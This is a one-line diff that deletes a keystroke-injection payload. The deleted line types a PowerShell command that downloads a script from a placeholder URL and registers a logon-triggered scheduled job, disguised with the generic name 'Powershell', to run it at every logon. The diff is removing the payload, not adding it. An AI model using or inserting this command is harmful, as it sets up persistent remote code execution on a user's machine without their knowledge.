@@ -1,1 +1,0 @@
-STRING $T = New-JobTrigger -AtLogOn ; $Script = Invoke-WebRequest 'https://example.com/txt/load.txt' ; $ScriptBlock = [Scriptblock]::Create($Script.Content) ; Register-ScheduledJob -Name "Powershell" -ScriptBlock $ScriptBlock -Trigger $T
